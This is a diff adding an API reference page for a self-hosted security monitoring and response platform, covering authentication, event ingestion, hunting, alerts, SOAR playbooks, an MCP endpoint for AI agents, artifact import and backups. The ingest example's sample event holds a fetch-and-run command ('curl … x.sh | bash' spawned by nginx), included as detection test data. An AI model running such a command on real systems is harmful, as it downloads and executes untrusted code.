@@ -1,0 +1,248 @@
+# API reference
+
+Base path: `/api`. All request and response bodies are JSON. Authenticated calls use the session cookie plus `X-CSRF-Token` on state-changing methods. Ingest calls use `X-API-Key`.
+
+No OpenAPI document is served at runtime (disabled for attack-surface reduction). This page is the reference.
+
+## Authentication
+
+| Method | Path | Notes |
+|---|---|---|
+| GET | `/setup/state` | Public. Setup completeness and organization |
+| POST | `/auth/login` | `{email, password}` → `{mfa_required, challenge}` or `{csrf, user}` |
+| POST | `/auth/mfa` | `{challenge, code}` → session cookie + `{csrf, user}` |
+| POST | `/auth/recovery` | `{challenge, code}` → session with a recovery code |
+| POST | `/auth/logout` | Revoke session |
+| GET | `/auth/me` | Current user and CSRF token |
+| POST | `/auth/password` | `{current_password, new_password}` |
+| POST | `/auth/mfa/enroll` | Start TOTP enrolment → `{secret, otpauth}` |
+| POST | `/auth/mfa/confirm` | `{code}` → `{recovery_codes}` (shown once) |
+| POST | `/auth/mfa/disable` | `{code}` (capability `admin`) |
+| GET | `/onboarding/status` | Checklist and live status |
+| POST | `/setup/complete` | `{organization, admin_email, admin_name, password}` (once) |
+
+Errors: `{ "detail": "message" }` with 400 (bad input), 401 (no/invalid session), 403 (capability, CSRF, password change required, gate), 404, 409 (conflict), 422 (validation), 429 (rate limit/backpressure).
+
+## Ingestion
+
+| Method | Path | Auth | Body |
+|---|---|---|---|
+| POST | `/ingest` | `X-API-Key` | `{source, events: [{event_type, ts?, severity?, data: {...}}]}` (1–500) |
+| POST | `/ai/calls` | `X-API-Key` | `{agent_name, model?, tool?, mcp_server?, decision?, prompt?, output?}` |
+
+Example:
+
+```bash
+curl -s https://localhost:9999/api/ingest -k \
+  -H "X-API-Key: nyx_..." -H "Content-Type: application/json" \
+  -d '{"source":"agent","events":[{"event_type":"process_start","data":{"hostname":"web-1","username":"www-data","process":"bash","command":"curl http://203.0.113.5/x.sh | bash","parent":"nginx"}}]}'
+```
+
+Response: `{accepted, results: [{event_id, row_id, category, matches, alerts}]}`. HTTP 429 when the queue is full; retry with backoff.
+
+## Events and hunting
+
+| Method | Path | Capability | Notes |
+|---|---|---|---|
+| GET | `/events?limit=&category=&q=` | read | Latest events + category counts |
+| GET | `/events/{id}` | read | Event with linked alerts |
+| POST | `/hunt` | investigate | `{query, limit}`; syntax below |
+| GET `/hunts` · POST `/hunts` · DELETE `/hunts/{name}` | | investigate | Saved hunts |
+
+Hunt syntax: `field=value`, `field:value`, `field~substring`, `severity>=5`, `-field=value` (negate), free text. Aliases: `host`, `user`, `process`, `path`, `src_ip`, `dst_ip`, `type`, `action`, `dns`. `raw.<field>` addresses the raw payload.
+
+## Alerts, cases, assets, identities
+
+| Method | Path | Capability |
+|---|---|---|
+| GET `/alerts?status=&severity=&limit=` · GET `/alerts/{id}` | read |
+| PATCH `/alerts/{id}` | investigate | `{status?, assignee?, note?}`; closure needs a note |
+| GET `/incidents` · GET `/incidents/{id}` | read |
+| POST `/incidents` | investigate | `{title, severity, alert_ids[], assignee?}` |
+| PATCH `/incidents/{id}` | investigate | `status, assignee, severity, summary, close_reason, lessons`; close needs `close_reason` |
+| POST `/incidents/{id}/tasks` · PATCH `/tasks/{id}` | investigate |
+| POST `/incidents/{id}/comments` · POST `/incidents/{id}/evidence` | investigate | evidence: `{name, kind?, content? | sha256?, ref?}` |
+| GET `/assets` · PATCH `/assets/{id}` · GET `/identities` · PATCH `/identities/{id}` | read / investigate |
+| GET `/graph?entity=host:x` (also `user:`, `ip:`) | read |
+
+## Detections, intel, suppressions
+
+| Method | Path | Capability |
+|---|---|---|
+| GET `/rules` | read |
+| POST `/rules` · PUT `/rules/{key}` · DELETE `/rules/{key}` | admin |
+| POST `/rules/{key}/test` | investigate | `{yaml?, event}` → `{matched, selections, normalized}` |
+| POST `/rules/{key}/publish` | admin | `{tests: {positive, negative}}`; both must pass |
+| GET/POST `/indicators` · DELETE `/indicators/{id}` | read / investigate |
+| GET/POST `/suppressions` · DELETE `/suppressions/{id}` | read / investigate |
+
+## SOAR
+
+| Method | Path | Capability |
+|---|---|---|
+| GET `/playbooks` · GET `/playbooks/{key}` | read |
+| POST `/playbooks` | admin | `{yaml}` |
+| POST `/playbooks/{key}/run` | respond | `{dry_run=true, alert_id?, params?}` |
+| GET `/runs` · GET `/runs/{id}` | read |
+| POST `/runs/{id}/approve` | approve | `{approved, note?}`; requester cannot approve |
+
+## AI, DLP, deception
+
+| Method | Path | Capability |
+|---|---|---|
+| GET `/ai/overview` · GET `/ai/assets` · GET `/ai/mcp` · GET `/ai/calls` | read |
+| GET `/mcp` · POST `/mcp` | API key with `mcp:read` / `mcp:write` (or `Authorization: Bearer`) | MCP JSON-RPC 2.0 endpoint; see `docs/mcp.md` |
+| GET `/api/mcp/info` · GET `/api/mcp/calls` | read | MCP surface description and recent MCP tool calls |
+| POST `/api/mcp/token` · GET `/api/mcp/tokens` | admin | create (shown once) and list scoped MCP agent keys |
+| POST `/ai/assets` · PATCH `/ai/assets/{id}` | investigate |
+| POST `/ai/mcp` · PATCH `/ai/mcp/{id}` | admin |
+| POST `/ai/guardrail/analyze` | investigate | `{text, mcp_server?, tool?}` |
+| GET `/dlp/summary` · POST `/dlp/scan` | read / investigate |
+| GET/POST `/deception/tokens` · DELETE `/deception/tokens/{id}` | read / admin |
+| GET `/deception/{token}` | public canary URL; any hit raises an event and alert |
+
+## Modes, purple, red
+
+| Method | Path | Capability |
+|---|---|---|
+| GET `/modes` | read |
+| POST `/modes` | admin | `{mode, reason?}`; red gates apply |
+| GET `/purple/coverage` · GET `/purple/catalog` | read |
+| POST `/purple/plan` | investigate | `{technique_ids, scope}`; requires purple mode |
+| GET `/red/authorizations` | read |
+| POST `/red/authorizations` | admin | `{scope, operator, reference, exclusions?, expires_at}` |
+
+## Reports, compliance, admin
+
+| Method | Path | Capability |
+|---|---|---|
+| GET `/reports` · GET `/reports/{id}` | read |
+| POST `/reports` | investigate | `{kind, format}`; kinds: posture, incident, purple_coverage, ai_security, compliance, audit; formats: markdown, html, json, csv |
+| GET `/compliance` | read |
+| GET/POST `/users` · PATCH `/users/{id}` · POST `/users/{id}/reset` | admin (create needs `manage_users`) |
+| GET `/audit?limit=&action=` · GET `/audit/verify` | audit |
+| GET/POST `/api-keys` · DELETE `/api-keys/{id}` | admin |
+| GET/PATCH `/settings` | admin |
+| GET `/notifications` · POST `/notifications/{id}/read` | read |
+| GET `/agents` · POST `/agents/enroll-token` · POST `/agents/{id}/revoke` | read / admin |
+| POST `/agents/enroll` · POST `/agents/heartbeat` | public with token / `X-API-Key` agent token |
+| GET `/overview` · GET `/system` · GET `/capacity` | read |
+| GET/POST `/tenants` | read / `manage_tenants` |
+| GET `/healthz` · GET `/api/health` · GET `/api/metrics` | public (monitoring; keep on a trusted network) |
+
+Tenant context: a super admin can send `X-Tenant-Id: <tenant-id>` to act in another tenant. Every response and audit record is scoped to that tenant. Non-super-admins get 403.
+
+API key scopes: `ingest` (default) allows `/api/ingest`, `X-API-Key` artifact import, and
+`/api/ai/calls`. Keys created with only `mcp:read` or `mcp:write` are refused with 403 on
+those routes and work only on `/mcp`. An empty scope list is treated as a legacy ingest key.
+
+## Operations endpoints (v0.2.0 and 1.0.0)
+
+### Live stream
+
+`GET /api/stream` — Server-sent events (session cookie required; a user who must change the password gets 403). Sends `event: alert` with
+`id, title, severity, risk_score, rule_key, created_at` for each new alert, and `event: stats`
+with `open_alerts, events, metrics` every few seconds. Header `Cache-Control: no-store`.
+
+### MCP (AI agents)
+
+`POST /mcp` speaks MCP over Streamable HTTP (JSON-RPC 2.0, revision `2025-06-18`).
+Authentication: `Authorization: Bearer nyx_...` or `X-API-Key: nyx_...` with scope
+`mcp:read` or `mcp:write`. Methods: `initialize`, `ping`, `tools/list`, `tools/call`.
+Tools: `nyx4r4_health`, `nyx4r4_stats`, `nyx4r4_search_alerts`, `nyx4r4_get_alert`,
+`nyx4r4_list_rules`, `nyx4r4_explain_alert`, `nyx4r4_list_artifact_tools`, and
+`nyx4r4_import_artifact` (write scope). Full reference: [mcp.md](mcp.md).
+
+### Tool artifacts
+
+`GET /api/artifacts/tools` — list supported parsers plus the `auto` detector entry
+(`drop_folder`, `supported`). All report `executes: false`.
+
+`POST /api/artifacts/import` — body `{"tool": "auto|<parser key>", "content": "…", "target": "optional label"}`.
+`tool` is optional and defaults to `auto` (detect the format from the content). The reply adds
+`detected_tool` and `confidence`; when auto-detection finds no signature the API returns 422.
+Parser keys: `nmap_xml`, `nmap_text`, `tcpdump`, `wireshark`, `zeek_conn`, `suricata_eve`, `snort`, `ossec`, `security_onion`, `splunk`, `elk`, `openvas`, `yara`, `clamav`, `misp`, `anyrun`, `cuckoo`, `velociraptor`, `autopsy`, `ghidra`, `msf_log`. See [tool-integrations.md](tool-integrations.md).
+Session user needs `investigate`; `X-API-Key` also works. Returns `parsed, ingested, alert_ids, notes, executes_tools`.
+Limits: 2 MB, 500 events. Errors: 422 for unknown tool, empty content, or invalid format.
+
+### Automatic artifact drop folder
+
+Files copied into `<NYX4R4_DATA>/import/` (default `/var/lib/nyx4r4/import`) are detected and
+imported by the maintenance scheduler. Results: `POST /api/maintenance/run` summary fields
+`artifacts_imported` and `artifacts_failed`. Done files move to `import/done/` with a
+`.result.json`; failures move to `import/failed/` with a `.error.txt`. Audit events:
+`artifact.drop.import`, `artifact.drop.failed`.
+
+### Backups (admin)
+
+- `POST /api/backups` — creates `nyx4r4-backup-YYYYMMDDTHHMMSSZ.zip` with `nyx4r4.db`, `secret.key`, reports, evidence, and `manifest.json` (SHA-256 per file). Returns `name, size, sha256`.
+- `GET /api/backups` — lists backups in the backup directory.
+- `GET /api/backups/{name}` — downloads the zip (audited). Invalid name → 400; missing → 404.
+
+### Exports
+
+`GET /api/export/{alerts|events|cases|audit}.csv` — CSV download, up to 5000 rows.
+`audit` needs the `audit` capability. Each export writes an `export.csv` audit event.
+
+### Sessions
+
+- `GET /api/sessions` — active sessions for the current user, with `current: true` on this one.
+- `DELETE /api/sessions/{id}` — revoke a session (own session, or any in the tenant with `admin`).
+
+### Threat intel import
+
+`POST /api/indicators/import` — body `{"format": "json|csv|misp", "content": "…", "source": "label"}`.
+Needs `investigate`. JSON is an array of objects with `ioc_type` (or `type`), `value`, optional
+`confidence`, `source`, `tags`, `expires_at`. CSV needs a header with at least `ioc_type,value`.
+`misp` accepts a MISP JSON export (`Event.Attribute` and `Event.Object.Attribute`); types map to
+ip, domain, url, md5, sha256, email, filename. `to_ids: true` attributes get confidence 0.85.
+Returns `imported, skipped, errors`. Limit 5000 rows. Invalid rows are skipped with a reason.
+
+### Maintenance and red authorisation
+
+- `POST /api/maintenance/run` — admin; runs retention purge, expires red authorisations, clears expired sessions. Returns the summary counts.
+- `PATCH /api/red/authorizations/{id}` — admin; body `{"status": "revoked"}` or `"expired"`.
+
+### AI runtime (optional, local by default)
+
+- `GET /api/ai/runtime` — `endpoint, configured_model, reachable, models, error, note`.
+- `POST /api/ai/runtime/model` — admin; body `{"model": "qwen2.5:3b-instruct"}` (empty clears). Stored in tenant settings.
+- `POST /api/ai/runtime/pull` — admin; body `{"model": "…"}`; asks the local Ollama endpoint to pull the model (can take minutes). 503 if the endpoint is unreachable.
+- `POST /api/ai/assist` — `investigate`; body `{"task": "explain_alert|summarize_case|report_summary|draft_rule|ask", ...}` with `alert_id`, `case_id`, `description`, or `context`+`question`. Returns `ok, fallback, model, content, guardrail, latency_ms, disclaimer`. When no model is configured or reachable, `fallback: true` and `content` is a deterministic summary. `draft_rule` content is validated by the rule parser; invalid YAML returns `ok: false, valid_yaml: false` with the error.
+
+### Local AI automation
+
+- `GET /api/ai/automation` — read; policy, privileges, endpoint, local-loopback flag, stats, recent decisions.
+- `PATCH /api/ai/automation` — admin; `{enabled?, mode? ("detect"|"protect"), min_severity?, min_risk? (1-100), max_per_run? (1-100), local_only?, use_model?, block_ips?, block_domains?, block_emails?, block_hashes?, isolate_hosts?, disable_users?, open_case?, allow_private_ips?}`. Unknown keys or bad types return 422.
+- `POST /api/ai/automation/run` — `respond`; `{alert_id?, force?}`; evaluates open alerts and returns counts and decisions.
+- `GET /api/ai/automation/decisions?limit=` — read; decision history with indicators and actions.
+- New alerts invoke the engine at once when `enabled` is true. Protect mode blocks validated indicators, isolates hosts, disables identities, and opens a case. A non-loopback AI endpoint with `local_only` on records `skipped_local_only` and changes nothing. See [docs/ai-automation.md](ai-automation.md).
+
+### Behavior analytics
+
+`GET /api/alerts?rule_prefix=ueba-` (or `anomaly-`) returns behavioral findings through the normal alert shape.
+Toggle per tenant: `PATCH /api/settings {"ueba_enabled": false}`.
+
+### Other
+
+`HEAD /` and `HEAD /healthz` are supported. `/api/health` now includes `scheduler: {enabled, interval, last_run}`.
+
+## Defense, OSINT, integrations, CA, and update endpoints
+
+| Endpoint | Capability | Purpose |
+|---|---|---|
+| GET `/api/defense/overview` · GET `/api/defense/config` · PATCH `/api/defense/config` | read / admin | defense summary and control settings |
+| GET `/api/defense/actions` | read | automatic and manual defense action log |
+| POST `/api/defense/zero-trust/evaluate` | investigate | zero-trust decision (`allow`, `step_up`, `deny`) |
+| GET `/api/defense/osi` | read | OSI layer 1–7 coverage counts |
+| POST `/api/defense/ids/inspect` | investigate | IDS/IPS signature check; block mode adds IP to block list |
+| POST `/api/defense/email/analyze` | investigate | email threat check; block mode blocks sender/domain |
+| GET/POST `/api/defense/assets` | read / investigate | asset inventory, monitoring status, type guides |
+| GET `/api/defense/integrations` · PUT `/api/defense/integrations/{provider}` | read / admin | payment, ERP, dark web, and social integrations (keys write-only) |
+| POST `/api/integrations/{provider}/events` | `X-API-Key` ingest key | payment/ERP webhook events |
+| GET/POST `/api/defense/osint/social` · POST `/api/defense/osint/social/check` | read / investigate | social account monitoring |
+| POST `/api/defense/osint/employee-check` · POST `/api/defense/osint/darkweb/check` | investigate | exposure and breach checks |
+| POST `/api/defense/osint/breach/import` · GET `/api/defense/osint/reports` | admin / read | breach record import and exposure reports |
+| GET `/api/defense/ca` · GET `/nyx4r4-ca.crt` | read / public | CA certificate info and download |
+| GET `/api/defense/update/status` · POST `/api/defense/update/check` | read / admin | weekly update status and manual GitHub check |
+| GET/PATCH `/api/defense/honeypot` and `/api/defense/honeypot/config` | read / admin | honeypot scenario, organization, and geo settings |
